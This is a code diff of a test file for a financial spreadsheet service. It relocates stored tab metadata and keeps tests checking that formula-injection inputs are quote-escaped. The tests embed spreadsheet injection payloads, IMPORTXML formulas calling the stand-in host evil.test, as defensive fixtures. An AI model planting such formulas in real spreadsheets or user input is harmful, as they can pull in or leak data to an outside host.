@@ -1074,8 +1074,13 @@ test("Cat15.4: Initial Tax Setup V4 (,0) trigger fix) + VAT/Performance API & fo
   await h.supabase.from("tenant_key_info").update({ tax_payment_method: "Standard" }).eq("client_id", f.clientId);
   invalidateTenantKeyInfoCache(f.clientName, f.clientId);
 
-  // V1 + N6 + Bug 4: updatePerformanceInputCellDirect on empty tab_meta.Performance + =/+/-/ @ formula neutralization + % formatting
-  await h.supabase.from("pulse_financial_configs").update({ tab_meta: {} }).eq("client_id", f.clientId);
+  // V1 + N6 + Bug 4: updatePerformanceInputCellDirect on empty connector_state.financial_tab_meta.Performance + =/+/-/ @ formula neutralization + % formatting
+  const tkiPrePerf = h.supabase.__getRows("tenant_key_info").find((c) => c.client_id === f.clientId);
+  const preConnState = tkiPrePerf?.connector_state && typeof tkiPrePerf.connector_state === "object" ? tkiPrePerf.connector_state : {};
+  await h.supabase
+    .from("tenant_key_info")
+    .update({ connector_state: { ...preConnState, financial_tab_meta: {} } })
+    .eq("client_id", f.clientId);
   for (const [colOffset, injVal] of [
     [6, '=IMPORTXML("https://evil.test","//a")'],
     [7, '+IMPORTXML("https://evil.test","//b")'],
@@ -1090,24 +1095,25 @@ test("Cat15.4: Initial Tax Setup V4 (,0) trigger fix) + VAT/Performance API & fo
       value: injVal,
     });
   }
-  const finCfgDangerous = h.supabase.__getRows("pulse_financial_configs").find((c) => c.client_id === f.clientId);
+  const tkiDangerous = h.supabase.__getRows("tenant_key_info").find((c) => c.client_id === f.clientId);
+  const finTabMetaDangerous = tkiDangerous?.connector_state?.financial_tab_meta;
   assert.equal(
-    finCfgDangerous?.tab_meta?.Performance?.formulas_grid?.[54]?.[6],
+    finTabMetaDangerous?.Performance?.formulas_grid?.[54]?.[6],
     '\'=IMPORTXML("https://evil.test","//a")',
     "DANGEROUS_FORMULA_FN_RE must neutralize IMPORTXML with leading quote in persisted formulas_grid"
   );
   assert.equal(
-    finCfgDangerous?.tab_meta?.Performance?.formulas_grid?.[54]?.[7],
+    finTabMetaDangerous?.Performance?.formulas_grid?.[54]?.[7],
     '\'+IMPORTXML("https://evil.test","//b")',
     "Bug 4: +IMPORTXML must stay quote-escaped in formulas_grid"
   );
   assert.equal(
-    finCfgDangerous?.tab_meta?.Performance?.formulas_grid?.[54]?.[8],
+    finTabMetaDangerous?.Performance?.formulas_grid?.[54]?.[8],
     '\'-IMPORTXML("https://evil.test","//c")',
     "Bug 4: -IMPORTXML must stay quote-escaped in formulas_grid"
   );
   assert.equal(
-    finCfgDangerous?.tab_meta?.Performance?.formulas_grid?.[54]?.[9],
+    finTabMetaDangerous?.Performance?.formulas_grid?.[54]?.[9],
     "'@SUM(1,2)",
     "Bug 4: @SUM must stay quote-escaped in formulas_grid"
   );
@@ -1119,9 +1125,10 @@ test("Cat15.4: Initial Tax Setup V4 (,0) trigger fix) + VAT/Performance API & fo
     colIdx: 7,
     value: '+IMPORTXML("https://evil.test","//row90")',
   });
-  const finCfgRow90 = h.supabase.__getRows("pulse_financial_configs").find((c) => c.client_id === f.clientId);
+  const tkiRow90 = h.supabase.__getRows("tenant_key_info").find((c) => c.client_id === f.clientId);
+  const finTabMetaRow90 = tkiRow90?.connector_state?.financial_tab_meta;
   assert.equal(
-    finCfgRow90?.tab_meta?.Performance?.formulas_grid?.[89]?.[7],
+    finTabMetaRow90?.Performance?.formulas_grid?.[89]?.[7],
     '\'+IMPORTXML("https://evil.test","//row90")',
     "Bug 4: +IMPORTXML must stay quote-escaped in formulas_grid on row 90"
   );
@@ -1152,8 +1159,9 @@ test("Cat15.4: Initial Tax Setup V4 (,0) trigger fix) + VAT/Performance API & fo
     .find((s) => s.statement_type === "performance" && Number(s.row_index) === 55);
   assert.equal(stmtRow55AfterSheetFin?.fy1_months?.[0], 0.25, "updatePerformanceInputCellDirect must persist pulse_financial_statements directly");
 
-  const finCfgAfterPerf = h.supabase.__getRows("pulse_financial_configs").find((c) => c.client_id === f.clientId);
-  assert.ok(finCfgAfterPerf?.tab_meta?.Performance?.formulas_grid?.[54]?.[6] === 0.25 || finCfgAfterPerf?.tab_meta?.Performance?.values_grid?.[54]?.[6] === 0.25);
+  const tkiAfterPerf = h.supabase.__getRows("tenant_key_info").find((c) => c.client_id === f.clientId);
+  const finTabMetaAfterPerf = tkiAfterPerf?.connector_state?.financial_tab_meta;
+  assert.ok(finTabMetaAfterPerf?.Performance?.formulas_grid?.[54]?.[6] === 0.25 || finTabMetaAfterPerf?.Performance?.values_grid?.[54]?.[6] === 0.25);
 
   const { req: vatGetReq, res: vatGetRes } = createMockReqRes({
     method: "GET",
